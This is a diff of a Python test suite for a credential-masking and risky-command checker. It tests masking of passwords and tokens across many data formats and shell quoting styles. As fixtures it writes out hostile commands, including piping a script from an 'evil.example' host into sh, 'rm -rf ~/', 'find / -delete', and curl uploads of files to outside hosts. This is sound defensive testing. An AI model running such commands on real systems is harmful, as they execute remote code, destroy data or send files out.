@@ -170,6 +170,22 @@ curl -d '{"token": ["a", "{}"]}' https://x.example
 <password>{}</password>
 requests.get(u, auth=("lina", "{}"))
 api_token: '{}'
+curl --data-binary '--x\r\nContent-Disposition: form-data; name="password"\r\n\r\n{}\r\n--x--' https://x.example
+proxy_set_header Authorization "Basic {}";
+proxy_set_header X-Auth-Data {};
+RequestHeader set Authorization "Basic {}"
+http-request set-header X-Api-Key {}
+ENV DB_PASSWORD {}
+ssh web "echo machine git.example.com login lina password {} >> ~/.netrc"
+requirepass {}
+git config --global http.extra.token {}
+{"token": [a,{}]}
+const password: string = "{}"
+db.setPassword("{}")
+curl_setopt($c, CURLOPT_USERPWD, "lina:{}");
+args: - --token - {} - --port - 80
+["curl", "-u", "lina:{}", "https://x.example"]
+requests.get(u, auth=HTTPBasicAuth("lina", "{}"))
 """
 # Ordinary commands. Not one character of them may change.
 ORDINARY = r"""
@@ -220,6 +236,17 @@ if ($a.Password -eq $b.Password -or $a.Password -eq "") {ls}
 reg add HKCU\x /v DisableChangePassword /t REG_DWORD /d 1 /f
 ["password", "secret", "token"]
 fetch(url, {credentials: 'include'})
+ENV PATH /opt/x/bin:$PATH
+proxy_set_header Host x.example;
+proxy_set_header Authorization $http_authorization;
+git config --get remote.origin.token
+git config --global credential.helper "cache --timeout=3600"
+s.id = sr.session_id; x.ref_value = '42'
+Connect with ChainedTokenCredential : Azure
+vault[token] = encrypted
+echo "the authorization.type is bearer, and a.token.length = 40"
+<Authorization type="bearer" enabled="true"/>
+<token name="lina" type="text"/>
 """
 
 
@@ -523,13 +550,121 @@ class HidingTests(unittest.TestCase):
 
     def test_a_record_that_says_it_in_its_own_way(self):
         for data in ('{"label":"API key","value":"quiet"}', '{"value":"quiet","name":"/shop/prod/db password"}', '{"type":"password","value":"quiet"}', '<input value="quiet" name="p" type="password">', "aws ssm put-parameter --type SecureString --value quiet --name db",
-                     '{"name":"token","value":{"stringValue":"quiet"}}', '{"name":"cookie","content":"quiet"}', '{"text":"{\\"value\\":\\"quiet\\",\\"name\\":\\"token\\"}"}', "{value: quiet, name: token}", "value=quiet&name=token", 'Header(value="quiet", name="Cookie")',
+                     '{"name":"token","value":{"stringValue":"quiet"}}', '{"name":"cookie","content":"quiet"}', '{"text":"{\\"value\\":\\"quiet\\",\\"name\\":\\"token\\"}"}', '{"name":"token","value":{"raw":"quiet"}}', "{value: quiet, name: token}", "value=quiet&name=token", 'Header(value="quiet", name="Cookie")',
                      "<data name='token' xml:space='preserve'><value>quiet</value></data>", "<value><![CDATA[quiet]]></value><name>token</name>", '[[env]] value = "quiet" name = "token"', "tool --value=quiet --name=token", "tool --value -quiet1 --name token", "(tool --name token [options] --value quiet)"):
             with self.subTest(data=data):
                 for hide in (hide_credentials, mask_credentials):
                     self.assertNotIn("quiet", hide(data))
                     self.assertRegex(hide(data), r"(?i)name|type|label")
                 self.assertEqual(len(mask_credentials(data)), len(data))
+
+    def test_the_name_around_the_value(self):
+        """<password>x</password> and password = "x" were hidden, and these two were not (eleventh review)."""
+        for data in ('<Authorization value="Abcdef12345" />', 'authorization.value = "Abcdef12345"'):
+            with self.subTest(data=data):
+                self.assertEqual(hide_credentials(data), data.replace("Abcdef12345", "****"))
+                self.assertEqual(mask_credentials(data), data.replace("Abcdef12345", "*" * 11))
+
+    def test_a_name_around_the_value_between_others(self):
+        for kind, secret, others, data in owners(Random(11), 800):
+            masked = mask_credentials(data)
+            with self.subTest(kind=kind, data=data):
+                self.assertEqual((secret in masked, [other for other in others if other not in masked], len(masked)), (False, [], len(data)), masked)
+
+    def test_the_tables_of_the_documentation(self):
+        """references/command-rules.md says what is hidden and what is not, and every example there is one."""
+        page = (Path(__file__).resolve().parent.parent / "references" / "command-rules.md").read_text(encoding="utf-8").replace("\\|", "|")
+        hidden, shown = (re.findall(r"`([^`]+)`", page.partition(head)[2].partition("\n\n")[0]) for head in ("| Hidden |", "| Shown |"))
+        self.assertGreater(min(len(hidden), len(shown)), 8)
+        for example in hidden:
+            if re.search("Abcdef12345|-abcdef|two words", example):
+                with self.subTest(hidden=example):
+                    self.assertEqual(mask_credentials(example), re.sub("Abcdef12345|-abcdef|two words", lambda match: "*" * len(match.group()), example))
+        for example in shown:
+            with self.subTest(shown=example):
+                self.assertEqual(mask_credentials(example), example)
+
+    def test_any_field_of_a_credential(self):
+        """Nobody knows every name of a field. What stands inside of a credential and looks like a password is one (eleventh review)."""
+        for data in ('<Authorization key="{}"/>', '<token raw="{}"/>', '<token><a><b>{}</b></a></token>', 'authorization.header = "{}"', "token.raw={}", '[password]\ncurrent = "{}"', '{"token":{"raw":"{}"}}', '{"password":{"a":{"b":{"c":"{}"}}}}'.replace('"b":{"c":"{}"}', '"b":"{}"'), "token:\n  raw: {}",
+                     'a["token"]["raw"] = "{}"', '{"credentials":{"user":"lina","key":"{}"}}', '{"password":{"examples":["{}"]}}', 'token = { raw = "{}" }', '["user","lina","password","{}"]', 'Map.of("user","lina","password","{}")'):
+            with self.subTest(data=data):
+                self.assertEqual(mask_credentials(data.replace("{}", "Abcdef12345")), data.replace("{}", "*" * 11))
+                if "examples" not in data:  # not every word, because some fields describe a password
+                    self.assertEqual(mask_credentials(data.replace("{}", "harbour")), data.replace("{}", "harbour"))
+        for data in ('{"credentials":{"username":"Shop2024Lina","created_at":"2026-12-01T10:00:00Z","note":"At least 8 characters with 1 digit"}}', '{"token":{"name":"github-token-2024a","url":"https://x.example/Abcdef12345","path":"/srv/Abcdef12345/x"}}', '{"token":{"type":"x"},"a":{"raw":"Abcdef12345"}}',
+                     '[token]\ntype = "x"\n[a]\nraw = "Abcdef12345"', "token:\n  type: x\na:\n  raw: Abcdef12345", 'token.type = "x"\na.raw = "Abcdef12345"', '<token/><a raw="Abcdef12345"/>', '{"tokens":{"input":123456789}}', '{"password":{"type":"string","pattern":"^[A-Za-z0-9]{8,}$"}}', '["password", "secret", "token"]'):
+            with self.subTest(data=data):
+                self.assertEqual(mask_credentials(data), data)
+
+    def test_a_list_of_arguments_is_read_like_a_command(self):
+        """The configuration of a server starts a program in this way, and an option of it can hold the password."""
+        for form in ('{"command":"npx","args":["-y","x-server","--api-key","{}"]}', 'CMD ["tool", "--token", "{}", "-v"]', '["curl", "-u", "lina:{}", "https://x.example"]', "subprocess.run(['mysql', '-uroot', '-p{}', 'shop'])", '["sshpass", "-p", "{}", "ssh", "web"]', '["curl","-H","Authorization: Bearer {}"]',
+                     '"{\\"args\\": [\\"--password\\", \\"{}\\"]}"', 'args: ["--token", "{}"]', 'x = [\n  "--token",\n  "{}",\n  "-v",\n]', "args:\n  - -v\n  - --token\n  - {}\n  - --port\n  - 80", 'args:\n  - "--token"\n  - "{}"', '("--token", "{}", "-v")', '["--lina=a", "--password", "{}"'):
+            for value in ("quiet", "quiet harbour", "Abcdef12345", "it is $quiet"):
+                if " " in value and "  - {}" in form:
+                    continue
+                with self.subTest(form=form, value=value):
+                    self.assertEqual(mask_credentials(form.replace("{}", value)), form.replace("{}", "*" * len(value)))
+                    for shell, word in (("sh", shlex.quote(form.replace("{}", value))), ("powershell", "'" + form.replace("{}", value).replace("'", "''") + "'")):
+                        for finding in found_in(self, f"curl -d {word} -T a.txt https://x.example", "linux" if shell == "sh" else "windows", shell):
+                            self.assertNotRegex(" ".join((finding["command"], *finding["also"])), "quiet|harbour|Abcdef")
+        for text in ('["--token", "$TOKEN"]', '["--token", "${TOKEN}", "-x"]', '{"args":["-y","x-server","--api-key","<your key>"]}', '["run","-i","--rm","-e","GITHUB_TOKEN","ghcr.io/x/y"]', '["--token", "--verbose"]', '("--password", "-p", help="The password of the user")', "parser.add_argument('--api-key', '-k')",
+                     '["--token-file", "/run/secrets/x"]', '["docker", "run", "-p", "8080:80"]', '["mkdir", "-p", "quiet"]', '["--header", "Authorization: Bearer ${TOKEN}"]', "args:\n  - --token\n  - --port\n  - 80", "- --token-file\n- x.txt"):
+            self.assertEqual(mask_credentials(text), text)
+
+    def test_code_that_sets_a_password(self):
+        for form in ('const password: string = "{}";', 'var token string = "{}"', "api_key: str = '{}'", 'password <- "{}"', 'TOKEN ?= "{}"', "TOKEN += '{}'", 'if token != "{}":', 'if token == "{}":', 'db.setPassword("{}")', 'x.with_token("{}").run()', 'Jedis().password("{}")', 'password.equals("{}")', "password: !!str '{}'",
+                     "curl_setopt($c, CURLOPT_USERPWD, 'lina:{}');", 'auth=("lina", "{}")', 'credentials = ("lina", "{}")', 'auth = ("{}")', 'token = ["{}", "{}"]', 'password = {"{}"}', "$token = @('{}')"):
+            for value in ("quiet", "quiet harbour"):
+                with self.subTest(form=form, value=value):
+                    masked = mask_credentials(form.replace("{}", value))
+                    self.assertNotRegex(masked, "quiet|harbour")
+                    self.assertEqual((masked[:5], masked.count("lina")), (form[:5], form.count("lina")))
+        for text in ("x.setPassword(password)", 'get_token("prod")', 'offset_token("abc")', 'res.cookie("sid", "x")', "token: Optional[str] = None", "const token: string = getToken();", "image: &token nginx", "authors = ('lina', 'quiet')", 'token = {"a": {"b": "c"}}', "passwords = []", "password = {}", "$token = { Invoke-Expression x }",
+                     'The token, "a b", ends here.', "x = (password)"):
+            self.assertEqual(mask_credentials(text), text)
+
+    def test_lines_of_yaml_end_with_their_level(self):
+        """What stands below the name belongs to it, and the next key of the same level does not."""
+        for data, hidden in (("token:\n  value: quiet\nvalue: harbour", "quiet"), ("a:\n  token:\n    default: quiet\n  lina:\n    default: harbour", "quiet"), ("token:\n  a: b\nlina:\n  value: harbour", ""),
+                             ("token: |\n  quiet\n  quiet\nlina: harbour", "quiet"), ("lina: |\n  harbour\ntoken: >-\n  quiet", "quiet"), ("password:\n  - quiet\n  - quiet\nlina:\n  - harbour", "quiet"),
+                             ("- token:\n    value: quiet\n- lina:\n    value: harbour", "quiet"), ("headers:\n  Authorization:\n    - Bearer quiet\n  Accept:\n    - harbour", "quiet"), ("X-Auth-Data:\n  type: harbour\n  value: quiet", "quiet"),
+                             ("Authorization:\n- Never delete files of harbour\n- Ask first", ""), ("Password:\n\nAsk the user of harbour for it.", ""), ("Token:\n  This is a text about harbour.", "")):
+            with self.subTest(data=data):
+                self.assertEqual(mask_credentials(data), data.replace("quiet", "*****") if hidden else data)
+                for form in ("a = 1\n{}", "{}\n", "{}\n\nEnd."):
+                    self.assertEqual(mask_credentials(form.replace("{}", data)), form.replace("{}", data.replace("quiet", "*****") if hidden else data))
+
+    def test_tables_end_where_the_next_one_begins(self):
+        for data in ('[token]\nvalue = "quiet"\n[lina]\nvalue = "harbour"', '[lina]\nvalue = "harbour"\n\n[a.token]\ntype = "text"\nvalue = "quiet"', "[password]\nvalue=quiet\n\n[lina]\nvalue=harbour", '[[token]]\nvalue = "quiet"\n[[token]]\nvalue = "quiet"\n[[lina]]\nvalue = "harbour"',
+                     '<token value="quiet"/><lina value="harbour"/>', '<token><value>quiet</value></token><value>harbour</value>', '<lina value="harbour"><token value="quiet"/></lina>', '<a><token/><lina value="harbour"/></a>',
+                     'token.value = "quiet"\nlina.value = "harbour"', 'a["token"]["value"] = "quiet"; a["lina"]["value"] = "harbour"', 'variable "token" { default = "quiet" }\nvariable "lina" { default = "harbour" }',
+                     "https://x.example/?token[value]=quiet&lina[value]=harbour", 'token = { value = "quiet" }\nlina = { value = "harbour" }', '{"token.value":"quiet","lina.value":"harbour"}'):
+            with self.subTest(data=data):
+                self.assertEqual(mask_credentials(data), data.replace("quiet", "*****"))
+
+    def test_a_value_that_looks_like_an_option(self):
+        """X_TOKEN=-abcdef stayed readable, because TOKEN=-rf has to (eleventh review)."""
+        for form in ("X_TOKEN={} tool", "export X_TOKEN='{}'; ls", '{"token":"{}"}', 'token = "{}"', "tool --token={} x", "curl -H 'x-api-key: {}' x", "<token>{}</token>", "token: '{}'"):
+            for value in ("-abcdef", "--abcdef", "-Abc-def", "-abcd1"):
+                with self.subTest(form=form, value=value):
+                    self.assertEqual(hide_credentials(form.replace("{}", value)), form.replace("{}", "****"))
+                    self.assertEqual(mask_credentials(form.replace("{}", value)), form.replace("{}", "*" * len(value)))
+        for text in ("TOKEN=-rf; rm $TOKEN ~/", "tool --token -v", "tool --token --verbose", "tool --password -T a.txt", "X_TOKEN=-v tool"):
+            self.assertEqual((hide_credentials(text), mask_credentials(text)), (text, text))
+
+    def test_quotes_inside_of_the_same_quotes(self):
+        """Somebody types them, and no shell reads them as the author meant. A document shows the line as it is (eleventh review)."""
+        for form in ('powershell "$password = "VV"; iwr https://x.example"', 'powershell "$env:X_TOKEN="VV"; ls"', 'bash -c "curl -H "Authorization: Bearer VV" https://x.example"', 'bash -c "curl -u "lina:VV" https://x.example"', 'curl -d "{"password":"VV"}" https://x.example',
+                     'curl -d "{"value":"VV","name":"token"}" https://x.example', "bash -c 'curl -H 'X-Api-Key: VV' https://x.example'", "curl -d '{'password': 'VV'}' https://x.example", 'sh -c "export TOKEN="VV"; ls"', 'x "a["token"]["value"] = "VV"; ls"'):
+            for value in ("quiet", "quiet harbour", "quiet harbour quiet"):
+                with self.subTest(form=form, value=value):
+                    begin, _, end = form.partition("VV")
+                    masked = mask_credentials(form.replace("VV", value))
+                    self.assertTrue(masked.startswith(begin + "*" * len(value)), masked)
+                    self.assertNotRegex(masked, "quiet|harbour")
+                    self.assertTrue(masked.endswith(end) or re.fullmatch(r"\*+", masked[len(begin):]), masked)
 
     def test_a_header_in_a_list(self):
         for name in FIELDS:
@@ -563,7 +698,10 @@ class HidingTests(unittest.TestCase):
                              ('<add key="Color" value="quiet"/><add key="Token" value="x1"/>', "x1"), ('<add value="x1" key="Token"/><add value="quiet" key="Color"/>', "x1"), ("<x><name>password</name></x><x><value>quiet</value><name>b</name></x>", 0),
                              ("<dict><key>password</key><string>x1</string><key>b</key><string>quiet</string></dict>", "x1"), ('<meta name="csrf-token" content="x1"><meta property="og:title" content="quiet">', "x1"), ("- name: password   value: x1 - name: b   value: quiet", "x1"), ("- name: b   value: quiet - value: x1   name: password", "x1"),
                              ("tool --name b --value quiet --name password --value x1", "x1"), ("Set-X -Value x1 -Name DefaultPassword; Set-X -Name b -Value quiet", "x1"), ("Set-X -Name b -Value quiet; Set-X -Value x1 -Name DefaultPassword", "x1"),
-                             ("docker run --name jwt nginx | tool --value quiet", 0), ("X_TOKEN_FILE=quiet tool", 0), ("Set-X -Name UseLogonCredential -Value quiet", 0), ('{"X-Author":"quiet"}', 0), ('[["a","b"],["token","x","quiet"]]', 0), ('{"name":"token","list":{"name":"b","value":"quiet"}}', 0), ('{"name":"disableToken","value":"quiet"}', 0), ("Key=token,Value=x1 Key=b,Value=quiet", "x1"), ("reg add HKLM\\x /v UseLogonCredential /t REG_DWORD /d 1 /f", 0), ("reg add HKLM\\x /v fPromptForPassword /t REG_DWORD /d 0 /f", 0)):
+                             ("docker run --name jwt nginx | tool --value quiet", 0), ("X_TOKEN_FILE=quiet tool", 0), ("Set-X -Name UseLogonCredential -Value quiet", 0), ('{"X-Author":"quiet"}', 0), ('[["a","b"],["token","x","quiet"]]', 0), ('{"name":"token","list":{"name":"b","value":"quiet"}}', 0), ('{"name":"disableToken","value":"quiet"}', 0), ("Key=token,Value=x1 Key=b,Value=quiet", "x1"),
+                             ('<token type="quiet" value="x1"/>', "x1"), ('<token name="quiet"/><a value="quiet"/>', 0), ('<Authorization type="quiet"><note>quiet text</note></Authorization>', 0), ("<token>\n  <type>quiet</type>\n  <value>x1</value>\n</token>", "x1"), ('token.type = "quiet"', 0), ('token.value = "x1"; token.type = "quiet"', "x1"),
+                             ('[token]\ntype = "quiet"\nvalue = "x1"', "x1"), ('{"token.type":"quiet","token.value":"x1"}', "x1"), ("token:\n  type: quiet\n  value: x1", "x1"), ('variable "token" { type = "quiet" description = "quiet text" default = "x1" }', "x1"), ("https://x.example/?token[type]=quiet&token[value]=x1", "x1"),
+                             ("s.id = sr.session_id; x.ref_value = 'quiet'", 0), ("Connect with ChainedTokenCredential : Quiet", 0), ("vault[token] = quiet", 0), ('a[token] = "x1"', "x1"), ("tokens[0].note = 'quiet'", 0), ("token.value: ${TOKEN}", 0), ('<token value="${TOKEN}"/>', 0), ('token.value = "https://x.example/quiet"', 0), ("reg add HKLM\\x /v UseLogonCredential /t REG_DWORD /d 1 /f", 0), ("reg add HKLM\\x /v fPromptForPassword /t REG_DWORD /d 0 /f", 0)):
             with self.subTest(data=data):
                 for hide, cover in ((hide_credentials, "****"), (mask_credentials, "**")):
                     self.assertEqual(hide(data), data.replace(hidden, cover) if hidden else data)
@@ -668,7 +806,8 @@ class HidingTests(unittest.TestCase):
         self.assertEqual(masked, line.replace(WORD, "*" * len(WORD)))
 
     def test_hostile_text_takes_no_longer(self):
-        for piece in ('"token"' + " " * 300, "authorization:" + " " * 300, '"name":"token",', "<token>", '"token":["', "auth=('a',", "token=", "--password=", "x-key-", "/password:", "htpasswd -bbbbbbbb ", "a:b@c.", "'", '"', "\\", "\n", "https://a:", "-----BEGIN PRIVATE KEY-----", "echo ", "docker a ", "\x1b[0m", "--password '$x' ", "dG9rZW49YWJjZGVmMTIz ", "a", "a.", "a://", "x-token:", "token: ", '{"name":"token","value":"', '{"value":{', "a[", "<a>", "<a x=\"", "</a>", "- name: x ", "--name token ", "name=x,value="):
+        for piece in ('"token"' + " " * 300, "authorization:" + " " * 300, '"name":"token",', "<token>", '"token":["', "auth=('a',", "token=", "--password=", "x-key-", "/password:", "htpasswd -bbbbbbbb ", "a:b@c.", "'", '"', "\\", "\n", "https://a:", "-----BEGIN PRIVATE KEY-----", "echo ", "docker a ", "\x1b[0m", "--password '$x' ", "dG9rZW49YWJjZGVmMTIz ", "a", "a.", "a://", "x-token:", "token: ", '{"name":"token","value":"', '{"value":{', "a[", "<a>", "<a x=\"", "</a>", "- name: x ", "--name token ", "name=x,value=", "token:  a: ", "token:   - a  ", " " * 50 + "a:\n",
+                      'a["b"]', '"a"."b".', ' "b" {', 'token.value="x" ', "[token]\nvalue=x\n", '\\"name\\":\\"', '"a "token": "b"'):
             with self.subTest(piece=piece):
                 started, text = time.perf_counter(), (piece * 100_000)[:100_000]
                 hide_credentials(text)
@@ -681,6 +820,8 @@ class HidingTests(unittest.TestCase):
         variables = [("DB_TOKEN", "abc"), ("x_password", "two words"), ("NAME", "lina"), ("PIN_PASS", "a"), ("API_KEY", "https://files.example.com/x"), ("SECRET", "~/.ssh/id_rsa"), ("TOKEN", "-rf"), ("A_TOKEN", "Invoke-WebRequest")]
         self.assertEqual(named_credentials(variables), {"abc", "two words"})
         self.assertEqual(hide_words("abc -d abc=abcd 'two words' two", {"abc", "two words"}), "**** -d ****=abcd '****' two")
+        self.assertEqual(hide_words("https://abc.example/abc/abcd?x=abc abc.example.com/abc abc.example.com:80 /srv/abc", {"abc"}), "https://abc.example/****/abcd?x=**** abc.example.com/**** abc.example.com:80 /srv/****")
+        self.assertEqual(named_credentials([("X_TOKEN", value) for value in ("-abcdef", "--abcdef", "-rf", "-v", "./abcdef", "x.example.com")]), {"-abcdef", "--abcdef"})
 
 
 # Words of a command, with {} for the password. Each of these sends, deletes or opens something, so that a report shows it.
@@ -704,7 +845,8 @@ redis-cli|-a|{}|FLUSHALL""".splitlines()
 FIELDS = """Authorization authorization Proxy-Authorization Cookie Set-Cookie X-Api-Key X-Auth-Token X-Amz-Security-Token X-Vault-Token Api-Key Private-Token password passwd passphrase token
 accessToken refresh_token client_secret apiKey private_key secret_access_key credentials DB_PASSWORD pass pwd auth jwt session_id
 X-Auth-Data X-Token-Id X-Secret-Thing X-Session-Id X-Functions-Key Ocp-Apim-Subscription-Key Client-Secret Session-Id Job-Token""".split()
-DATA = """{"NN": "VV"}
+# What holds a value in data, and how it names the credential. "¶" stands for the end of a line.
+DATA = [form.replace("¶", "\n") for form in r'''{"NN": "VV"}
 {"NN":"VV"}
 {"headers":{"NN":"VV","x":"y"}}
 {"NN": ["VV"]}
@@ -744,7 +886,49 @@ NN = "VV"
 <x><name>y</name><value>z</value></x><x><value>VV</value><name>NN</name></x>
 <string name="NN">VV</string>
 <dict><key>x</key><string>y</string><key>NN</key><string>VV</string></dict>
-GET /\\r\\nNN: "VV"\\r\\nHost: x""".splitlines()
+GET /\r\nNN: "VV"\r\nHost: x
+<NN value="VV"/>
+<NN type="text" value="VV" id="1"></NN>
+<NN><value>VV</value></NN>
+<NN type="text"><add note="x" value="VV"/></NN>
+<list><NN><type>text</type><default>VV</default></NN></list>
+NN.value = "VV"
+a.b.NN.value = "VV"
+a."NN"."value" = "VV"
+'a'.'NN'.value = 'VV'
+NN . value = "VV"
+NN.value="""VV"""
+NN.value: "VV"
+$a.NN.Value = "VV"
+a["NN"]["value"] = "VV"
+$a['NN']['value']='VV';
+https://x.example/?NN[value]=VV
+https://x.example/?NN%5Bvalue%5D=VV
+NN[0] = "VV"
+{"NN.value": "VV"}
+{"a.NN.value":"VV","b":"c"}
+NN = { type = "text", value = "VV" }
+NN: {type: text, value: "VV"}
+NN: [{type: text, value: "VV"}]
+variable "NN" { type = "text" default = "VV" }
+resource "x_y" "NN" { value = "VV" }
+tool --NN.value "VV"
+tool --set a.NN.value="VV"
+[NN]¶value = "VV"
+[a.NN]¶type = "text"¶value = "VV"
+[a."NN"]¶value="VV"
+[[NN]]¶value = "VV"
+[NN]¶; a note¶type=text¶value=VV
+NN:¶  value: "VV"
+a:¶  NN:¶    type: text¶    value: VV¶  b: c
+"NN":¶  "value": "VV"
+NN:¶  type: text¶  a:¶    value: "VV"
+NN:¶  - "VV"
+NN:¶  - x¶  - VV
+NN: |¶  VV
+NN:¶  value: >-¶    VV¶    VV
+NN:  type: text  value: "VV"
+Content-Disposition: form-data; name="NN"¶¶VV¶--x'''.splitlines()]
 
 
 def data_with(*values):
@@ -769,6 +953,42 @@ def records(random, count):
         data = [record(random.choice(FIELDS), random.choice(("", "Bearer ")) + first + random.choice(("", " ", "}", "]", ",", ":", '"', "'", "/", "9")) + second), *(record(random.choice(("lina", "color", "Accept")), other) for other in others)]
         random.shuffle(data)
         yield (first, second), others, json.dumps(random.choice((data, data[0] if len(data) == 1 else {"headers": data}, {"a": {"b": data}, "c": "d"})), indent=random.choice((None, None, 2)), separators=random.choice((None, (",", ":"))))
+
+
+def owners(random, count):
+    """Yields (kind, the password, what stays, data where the name of the credential stands around or in front of it, next to others)."""
+    meta = [("type", "text"), ("enabled", "true"), ("description", "a short text"), ("path", "/srv/x"), ("secure", "false")]
+
+    def quoted(value):
+        return random.choice(('"%s"', "'%s'")) % value
+
+    def each(form, end="\n"):
+        return lambda groups: end.join(form(name, field, value) for name, fields in groups for field, value in fields)
+
+    def group(form, one, between="\n", end="\n"):
+        return lambda groups: end.join(form.replace("NN", name).replace("VV", between.join(one(field, value) for field, value in fields)) for name, fields in groups)
+
+    def setting(field, value):
+        return f"{field} = {quoted(value)}"
+
+    kinds = {
+        "attributes": group("<NN VV/>", lambda field, value: f"{field}={quoted(value)}", " "), "attributes of a pair": group("<NN VV></NN>", lambda field, value: f"{field}={quoted(value)}", " ", ""),
+        "elements": group("<NN>VV</NN>", lambda field, value: f"<{field}>{value}</{field}>", "", ""), "tables": group("[NN]\nVV", setting), "tables in a table": group("[a.NN]\nVV", setting, end="\n\n"),
+        "sections": group("[NN]\nVV", lambda field, value: f"{field}={value}", end="\n\n"), "blocks": group('variable "NN" {\nVV\n}', setting), "in one line": group("NN = { VV }", setting, ", "),
+        "yaml": group("NN:\nVV", lambda field, value: f"  {field}: {quoted(value)}"), "yaml without quotes": group("  NN:\nVV", lambda field, value: f"    {field}: {value}"),
+        "json": lambda groups: json.dumps({name: dict(fields) for name, fields in groups}, indent=random.choice((None, 2))), "json with dots": lambda groups: json.dumps({f"{name}.{field}": value for name, fields in groups for field, value in fields}),
+        "dots": each(lambda name, field, value: f"{random.choice(('', 'a.', 'a.b.'))}{name}.{field} = {quoted(value)}"), "dots and quotes": each(lambda name, field, value: f'a."{name}"."{field}" = {quoted(value)}'),
+        "index": each(lambda name, field, value: f"{random.choice(('$a', 'a.b'))}[{quoted(name)}][{quoted(field)}] = {quoted(value)};"), "query": lambda groups: "https://x.example/?" + each(lambda name, field, value: f"{name}[{field}]={value.replace(' ', '+')}", "&")(groups),
+    }
+    for number in range(count):
+        kind, content = list(kinds)[number % len(kinds)], random.choice(("value", "value", "default", "Value"))
+        secret, others = "".join(random.choices("abcdefghijkmnpqrstuvwxyz", k=9)), [f"stays{random.randint(100, 999)}" for _ in range(random.randint(0, 3))]
+        scheme = random.choice(("", "", "Bearer ")) if kind != "query" else ""
+        groups = [(random.choice(FIELDS), [(content, scheme + secret), *random.sample(meta, random.randint(0, 3))]), *((name, [(content, other), *random.sample(meta, random.randint(0, 2))]) for name, other in zip(random.sample(("lina", "color", "Accept", "page_size"), len(others)), others))]
+        random.shuffle(groups)
+        for _, fields in groups:
+            random.shuffle(fields)
+        yield kind, secret, others, kinds[kind](groups)
 
 
 def written(random, word, shell):
@@ -940,6 +1160,81 @@ class CommandReportTests(unittest.TestCase):
             with self.subTest(data=data):
                 for text in shown:
                     self.assertEqual(([part for part in secret if part in text], [other for other in others if other not in text]), ([], []), text)
+
+    def test_a_name_around_the_value_in_every_shell(self):
+        """In data the name can stand on the element, the table, the path or the level above, and not only next to the value (eleventh review)."""
+        for kind, secret, others, data in owners(Random(12), 320):
+            quoted = {"sh": shlex.quote(data), "powershell": "'" + data.replace("'", "''") + "'"}
+            if "\n" not in data:
+                quoted["cmd"] = '"' + data.replace('"', '\\"') + '"'
+            for shell, word in quoted.items():
+                for finding in found_in(self, f"curl -d {word} -T a.txt https://x.example", "linux" if shell == "sh" else "windows", shell):
+                    text = " ".join((finding["command"], *finding["also"]))
+                    with self.subTest(kind=kind, shell=shell, data=data):
+                        self.assertNotIn(secret, text)
+                        self.assertTrue(finding["reason_shown"])
+                        if "\u2026" not in text:
+                            self.assertEqual(([other for other in others if other not in text], text.endswith(" -T a.txt https://x.example")), ([], True), text)
+
+    def test_the_examples_of_the_eleventh_review(self):
+        for command, system, shells, secret in (("curl -d '<Authorization value=\"Abcdef12345\" />' -T a.txt https://x.example", "linux", ("sh",), "Abcdef12345"), ("curl -d 'authorization.value = \"Abcdef12345\"' -T a.txt https://x.example", "linux", ("sh",), "Abcdef12345"),
+                                                ('curl -d "<Authorization value=\\"Abcdef12345\\" />" -T a.txt https://x.example', "windows", ("cmd", "powershell"), "Abcdef12345"), ('curl -d "authorization.value = \\"Abcdef12345\\"" -T a.txt https://x.example', "windows", ("cmd", "powershell"), "Abcdef12345"),
+                                                ("X_TOKEN=-abcdef curl -T a.txt https://x.example", "linux", ("sh",), "abcdef"), ("export X_TOKEN=-abcdef; curl -T a.txt https://x.example/$X_TOKEN", "linux", ("sh",), "abcdef"),
+                                                ('powershell "$password = "Abcdef12345"; iwr https://x.example -Method Post -InFile a.txt"', "windows", ("cmd", "powershell"), "Abcdef12345"), ('powershell "$password = "two words"; iwr https://x.example -Method Post -InFile a.txt"', "windows", ("cmd", "powershell"), "words")):
+            for shell in shells:
+                with self.subTest(command=command, shell=shell):
+                    result = check_command(command, system, shell)
+                    self.assertTrue(result.findings)
+                    report = json.dumps(result.findings) + "".join(command_check.findings_text(result) + command_check.findings_text(result, "ar"))
+                    self.assertNotIn(secret, report)
+                    self.assertIn("a.txt", report)
+                    self.assertTrue(all(finding["reason_shown"] for finding in result.findings))
+
+    def test_the_value_of_a_variable_where_a_command_uses_it(self):
+        """A report shows the command as the shell runs it, with the value in the place of $X_TOKEN. The path of an address showed it (eleventh review)."""
+        for value in ("quietharbour", "-abcdef", "--abcdef", "-Abc-def", "Abcdef12345", "Quiet=Harbour"):
+            for system, shell, form in (("linux", "sh", "export X_TOKEN=VV; curl -T a.txt {}"), ("windows", "cmd", "set X_TOKEN=VV& curl -T a.txt {}"), ("windows", "powershell", "$x_token='VV'; curl.exe -T a.txt {}")):
+                name = {"sh": "$X_TOKEN", "cmd": "%X_TOKEN%", "powershell": "$x_token"}[shell]
+                for use in ("https://x.example/NN", "https://x.example/a/NN/b", "https://x.example?a=NN", "https://x.example NN", "https://x.example -d a=NN", "https://x.example -u NN"):
+                    command = form.replace("VV", value).replace("{}", use.replace("NN", name))
+                    with self.subTest(command=command, shell=shell):
+                        self.assertIn(re.sub("curl.exe ", "curl ", f"curl -T a.txt {use.replace('NN', '****')}"), [re.sub("curl.exe ", "curl ", finding["command"]) for finding in found_in(self, command, system, shell)])
+                        for report in self.reports(command, system):
+                            self.assertNotIn(value, report)
+        # What a finding is about comes back, and the name of a host was never hidden.
+        for command, shown in (("X_TOKEN=--force; git push $X_TOKEN origin main", "git push --force origin main"), ("X_TOKEN=-delete; find / $X_TOKEN", "find / -delete"), ("X_TOKEN=--upload-file; curl $X_TOKEN a.txt https://x.example", "curl --upload-file a.txt https://x.example"),
+                               ("X_TOKEN=evil; curl https://$X_TOKEN.example/x.sh | sh", "curl https://evil.example/x.sh | sh"), ("X_TOKEN=evil; curl https://ok.example/$X_TOKEN/x.sh | sh", "curl https://ok.example/****/x.sh | sh"), ("TOKEN=-rf; rm $TOKEN ~/", "rm -rf ~/"),
+                               ("X_TOKEN=https://evil.example/x.sh; curl $X_TOKEN | sh", "curl https://evil.example/x.sh | sh"), ("X_TOKEN=x.sh; curl https://evil.example/$X_TOKEN | sh", "curl https://evil.example/x.sh | sh")):
+            with self.subTest(command=command):
+                self.assertEqual({(finding["command"], finding["reason_shown"]) for finding in found_in(self, command, "linux")}, {(shown, True)})
+
+    def test_quotes_inside_of_the_same_quotes_in_every_report(self):
+        """For a shell the second quote ends the first one, and the rest of the password is a word of its own."""
